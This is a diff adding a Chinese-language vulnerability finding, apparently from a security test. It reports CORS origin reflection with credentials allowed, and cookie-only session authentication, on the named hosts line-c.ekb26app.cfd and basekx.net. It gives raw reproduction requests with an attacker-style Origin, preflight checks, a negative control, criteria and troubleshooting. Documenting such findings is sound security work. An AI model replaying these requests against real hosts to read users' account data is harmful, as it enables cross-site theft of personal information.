@@ -1,0 +1,96 @@
+# basekx App 线路主机 / 品牌镜像域 CORS 任意 Origin 反射 + Cookie-only 会话认证
+
+## 目标与关系
+- 本条打在 basekx App 线路配置下发的 API 主机 `line-c.ekb26app.cfd`，以及品牌镜像 `basekx.net`；两台均 Cloudflare 前置、指向同一后端。
+- 与 `www.basekx.com` 上的同型 CORS 缺陷（知识库条目 15033，含 CDN 不按 Vary:Origin/Accept-Encoding 分键的缓存投毒）互为补充：本条补上"这两台主机接受 token Cookie 作为会话凭据"的实测证据。
+- 路由：`/uc/u/user/infos`（账户信息，需登录）。
+
+## 前置条件
+1. 一个有效 basekx 会话 JWT（自建账号，只用只读 GET）。
+2. 执行机直连：`curl --noproxy '*'` 或 python `requests(trust_env=False)`，避免代理剥离 CORS 头。
+3. 服务端侧验证**不需要**受害者/浏览器；端到端跨站读取才需要受害者在 `line-c.ekb26app.cfd` / `basekx.net` 上持有 `token` Cookie。
+
+## 复现请求（HTTP 原文）
+
+### 1) 任意 Origin 逐字回显 + 允许凭据
+```
+GET /uc/u/user/infos HTTP/1.1
+Host: line-c.ekb26app.cfd
+Authorization: <JWT>
+platform: web
+version: 3.1.2
+tenantId: 1
+Origin: https://evil-i8238.example
+
+HTTP/1.1 200 OK          (body len=830)
+Access-Control-Allow-Origin: https://evil-i8238.example
+Access-Control-Allow-Credentials: true
+Access-Control-Expose-Headers: ..., Set-Cookie
+Vary: Origin, Access-Control-Request-Method, Access-Control-Request-Headers
+```
+ACAO 是**逐字回显**请求里的 Origin，不是 `*`；这正是带凭据跨源请求成立的形态。
+
+### 2) Origin: null 放行
+同请求改 `Origin: null` → 200/830B，`Access-Control-Allow-Origin: null`，`Access-Control-Allow-Credentials: true`。说明不拒绝 opaque origin（sandboxed iframe / data: 页面）
+
+### 3) 预检放行自定义认证/版本头
+```
+OPTIONS /uc/u/user/infos HTTP/1.1
+Host: basekx.net
+Origin: https://evil-i8238.example
+Access-Control-Request-Method: GET
+Access-Control-Request-Headers: version,authorization,platform,tenantid
+
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: https://evil-i8238.example
+Access-Control-Allow-Credentials: true
+Access-Control-Allow-Headers: version,authorization,platform,tenantid
+Access-Control-Allow-Methods: GET
+```
+浏览器会放行带 `version`/`authorization`/`platform`/`tenantid` 自定义头的跨源请求。
+
+### 4) ★ Cookie-only 会话认证（本条的增量证据）
+```
+GET /uc/u/user/infos HTTP/1.1
+Host: line-c.ekb26app.cfd
+Cookie: token=<JWT>
+version: 3.1.2
+Origin: https://evil-i8238.example
+
+HTTP/1.1 200 OK          (body len=830)
+{ ... googleSecurityStatus / securityLevel ... }   # 真实账户 JSON
+```
+不带 Authorization、只带 `Cookie: token=<JWT>` 即认证通过并返回完整账户 JSON ⇒ 该主机把 token Cookie 当会话凭据。跨站 `fetch(url,{credentials:'include'})` 携带的正是这种 Cookie。
+
+### 5) 阴性对照（必须有）
+无 Cookie、无 Authorization，只带任意 Origin：
+```
+GET /uc/u/user/infos HTTP/1.1
+Host: line-c.ekb26app.cfd
+Origin: https://evil-i8238.example
+
+HTTP/1.1 200 OK          (len=33)
+{"msg":"登录失效","code":403}
+```
+证明数据确实需要凭据，排除"接口本身公开"导致的误判。
+
+### 6) 品牌镜像同型
+`basekx.net` 对上述 1–4 全部同型（ACAO 逐字回显、ACAC:true、Origin:null 放行、Cookie-only 返回 830B）。
+
+## 判据
+必须同时满足，缺一即不成立：
+- ACAO **逐字回显**请求 Origin（回 `*` 或回目标自身站点都不算）；
+- ACAO 与 `Access-Control-Allow-Credentials: true` 同时出现；
+- 预检对自定义认证/版本头放行；
+- Cookie-only 能拿到真实业务数据，且零凭据对照失败。
+
+## 边界与证伪（为什么按 medium）
+- 未完成浏览器 `credentials:'include'` 跨源读回演示：执行机 Chromium 需 `--proxy-server=direct://` 才能出网，到位时自建 JWT 已于 16:56 被服务端吊销（只回 33B）。
+- 可利用性前提 = 受害者浏览器**在这两台主机本身**上持有 `token` Cookie。`www.basekx.com` 下发的 `domain=.basekx.com` Cookie 不会被发送到 `line-c.ekb26app.cfd` / `basekx.net`，该前提未证实。
+- 若后续观测到登录会在这两台主机 `Set-Cookie token=...`，则可升级为 high/confirmed 端到端。
+
+## 失败时的常见原因
+- 无 ACAO：请求经记录代理被剥离，改 `--noproxy '*'`。
+- ACAO 只回同站：存在 Origin 白名单。
+- 无凭据也返回数据：接口公开，不算 CORS 利用，换鉴权路由。
+- Cookie-only 返回 33B：主机只认 Authorization 头，或 JWT 过期/被吊销（本项目 JWT 存活只有数分钟，需现取现用）。
